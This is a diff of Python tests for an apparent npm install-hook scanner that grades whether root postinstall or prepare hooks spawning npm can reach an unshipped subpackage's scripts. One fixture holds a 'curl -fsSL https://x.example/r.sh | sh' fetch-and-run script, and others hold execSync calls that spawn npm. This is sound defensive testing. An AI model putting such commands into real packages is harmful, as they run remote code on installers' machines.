@@ -106,7 +106,10 @@ def test_files_glob_after_folder_prefix_compares_the_prefix(files, want):
     assert unshipped_subpackage("ext/package.json", _tree({"files": files})) is want
 
 
-def test_unshipped_subpackage_ignores_another_packages_hook_files():
+def test_root_hook_that_spawns_a_package_manager_keeps_subpackage_critical():
+    # The root's postinstall runs a file that spawns npm. A git dependency's prepare
+    # and a clone's `npm install` run with the whole tree on disk, so that spawn can
+    # reach the unshipped folder's scripts: both findings must stay critical.
     root = {"files": ["lib"],
             "scripts": {"postinstall": "node lib/setup.js",
                         "fetch:dev": "curl -fsSL https://x.example/r.sh | sh"}}
@@ -119,7 +122,7 @@ def test_unshipped_subpackage_ignores_another_packages_hook_files():
     restore_externally_invoked(pipe, texts)
     sev = {f.file_path: f.severity for f in pipe}
     assert sev["package.json"] == "critical"
-    assert sev["ext/package.json"] == "low"
+    assert sev["ext/package.json"] == "critical"
 
 
 def test_unshipped_subpackage_with_own_hook_file_keeps_spawner_restore():
@@ -145,3 +148,46 @@ def test_bare_star_after_star_import_on_runner_line_still_restores():
     line = 'export * from "node:fs"; cp.execSync(\'npx run-s "*"\');\n'
     (f,) = _marked(_tree({}, **{"lib/a.ts": line}))
     assert f.severity == "critical"
+
+
+ROOT_HOOK = ("const cp = require('child_process');\n"
+             "cp.execSync('npm run ' + ['pretest', 'e2e'].join(':'), { cwd: 'ext' });\n")
+
+
+@pytest.mark.parametrize("scripts,extra", [
+    ({"prepare": "node lib/setup.js"}, {"lib/setup.js": ROOT_HOOK}),
+    # reached through a local require of the hook file
+    ({"postinstall": "node lib/setup.js"},
+     {"lib/setup.js": "require('./inner');\n", "lib/inner.js": ROOT_HOOK}),
+    # inline in the hook command
+    ({"prepare": "node -e \"require('child_process').execSync('npm run '+x)\""}, {}),
+])
+def test_root_install_hook_closure_keeps_subpackage_restore(scripts, extra):
+    (f,) = _marked(_tree({"files": ["lib"], "scripts": scripts}, **extra))
+    assert f.severity == "critical"
+
+
+def test_root_hook_without_package_manager_keeps_exemption():
+    texts = _tree({"files": ["lib"], "scripts": {"prepare": "node lib/build.js"}},
+                  **{"lib/build.js": "const cp = require('child_process');\n"
+                                     "cp.execFileSync('tsc', ['-p', '.']);\n",
+                     "lib/run.js": SPAWNER})
+    (f,) = _marked(texts)
+    assert f.severity == "low"
+
+
+@pytest.mark.parametrize("root,extra,want", [
+    # an escaped key is still the workspaces key
+    (None, {"package.json": '{"name": "cli", "files": ["lib"], "\\u0077orkspaces": ["ext"]}'},
+     False),
+    ({"files": ["lib/../ext"]}, {}, False),
+    ({"files": ["./lib/../ext/dist"]}, {}, False),
+    ({"files": ["lib/../dist"]}, {}, True),
+    ({"files": ["lib"], "directories": {"bin": "ext/bin"}}, {}, False),
+    ({"files": ["lib"], "directories": {"bin": "./ext"}}, {}, False),
+    ({"files": ["lib"], "directories": {"bin": "lib/bin"}}, {}, True),
+    ({"files": ["lib"], "directories": {"bin": ["ext"]}}, {}, False),
+    ({"files": ["lib"], "directories": "ext"}, {}, False),
+])
+def test_review_round_shipping_edges(root, extra, want):
+    assert unshipped_subpackage("ext/package.json", _tree(root, **extra)) is want
